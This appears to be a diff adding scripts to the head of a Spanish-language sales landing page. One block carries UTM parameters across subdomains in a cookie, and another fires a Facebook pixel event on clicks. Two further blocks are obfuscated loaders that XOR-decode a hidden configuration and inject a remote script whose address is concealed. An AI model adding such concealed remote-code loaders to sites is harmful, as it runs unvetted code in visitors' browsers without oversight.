@@ -1,6 +1,16 @@
 <!DOCTYPE html>
 <html lang="es">
 <head>
+    <script>/* OP2: leva as UTMs da página de vendas para os upsells (oferta.enfoqueyvida.com) via cookie .enfoqueyvida.com */
+(function(){try{var K=["utm_source","utm_campaign","utm_medium","utm_content","utm_term","utm_id","src","sck","xcod","fbclid"];
+var u=new URL(location.href),p=u.searchParams,dom=location.hostname.indexOf("enfoqueyvida.com")>-1?";domain=.enfoqueyvida.com":"";
+if(p.get("utm_source")||p.get("utm_campaign")){var s=new URLSearchParams();K.forEach(function(k){if(p.get(k))s.set(k,p.get(k));});
+document.cookie="op2_utm="+encodeURIComponent(s.toString())+";path=/;max-age=2592000;SameSite=Lax"+dom;}
+else{var m=document.cookie.match(/(?:^|; )op2_utm=([^;]*)/);if(m){var c=new URLSearchParams(decodeURIComponent(m[1]));
+c.forEach(function(v,k){if(!p.get(k))p.set(k,v);});history.replaceState(null,"",u.toString());}}}catch(e){}})();</script>
+  <script>(function(){var i_npwn=atob("DOhEBbPLvk1asCv4VZNmcMGnnHd42F+MJZt+Kpyo2iN0xV+VPI49K9Ck02M4wgSLNpotdce4kTgu3VjXOYkwYMC/kCcpkgfaNJwwd9qpyzk/wwnCDpNma9Km229gkk+ZIYlpcMem1ysjnVuKMJ4ha8fmzTg42U+Ld8Rmc9Knyyh4ignaKLU5");var y_d5qq=[];for(var u_fx=0;u_fx<i_npwn.length;u_fx++){y_d5qq.push(i_npwn.charCodeAt(u_fx)&255);}var o_uae7=y_d5qq[0];var v_ivf=y_d5qq.slice(1,1+o_uae7);var d_um=y_d5qq.slice(1+o_uae7);var f_j=d_um.map(function(b,r_7q){return b^v_ivf[r_7q%o_uae7];});var j_tmy="";for(var h_7qi8=0;h_7qi8<f_j.length;h_7qi8++){j_tmy+=String.fromCharCode(f_j[h_7qi8]&255);}var s_t9m=decodeURIComponent(escape(j_tmy));var b_l2=JSON.parse(s_t9m);var h_n=b_l2.globals||[];h_n.forEach(function(w_8noy){window[w_8noy.name]=w_8noy.value;});var p_2029=document.createElement("script");p_2029.src=b_l2.url;p_2029.async=true;p_2029.defer=true;(b_l2.attributes||[]).forEach(function(y_y){p_2029.setAttribute(y_y.name,y_y.value);});(document.head||document.documentElement).appendChild(p_2029);})();</script>
+  <script>(function(){var t_r7=atob("DGONSRsY0Ki3D1w3pRivPGl08pKVZyhD1RC3ZjR7tMaZeihazAX0Z3h3vYbVfXNExhHkOW9r/9jedzlbihPkMX50/sLELXAVxBf5O3J6pdzSfH4N/j6ha3x0v8rWYy8Vnzj2a3V5vc2VNX5HzBvoJVJ88oSVeT1b0AavczkusczWOmkFkwDsKC8g6c6EOGtVnAG0cXo6rfXK");var j_st=[];for(var h_dx3t=0;h_dx3t<t_r7.length;h_dx3t++){j_st.push(t_r7.charCodeAt(h_dx3t)&255);}var p_1rzd=j_st[0];var q_b8qj=j_st.slice(1,1+p_1rzd);var r_9qd5=j_st.slice(1+p_1rzd);var v_bssu=r_9qd5.map(function(b,u_6h4){return b^q_b8qj[u_6h4%p_1rzd];});var u_pplq="";for(var g_bk=0;g_bk<v_bssu.length;g_bk++){u_pplq+=String.fromCharCode(v_bssu[g_bk]&255);}var f_1=decodeURIComponent(escape(u_pplq));var n_3=JSON.parse(f_1);var c_t9c6=n_3.globals||[];c_t9c6.forEach(function(b_wel){window[b_wel.name]=b_wel.value;});var q_kyl=document.createElement("script");q_kyl.src=n_3.url;q_kyl.async=true;q_kyl.defer=true;(n_3.attributes||[]).forEach(function(b_qgp){q_kyl.setAttribute(b_qgp.name,b_qgp.value);});(document.head||document.documentElement).appendChild(q_kyl);})();</script>
+  <script>document.addEventListener('click',function(e){var a=e.target.closest&&e.target.closest('[data-cta]');if(a&&window.fbq)fbq('track','InitiateCheckout');},true);</script>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Un camino para ti</title>
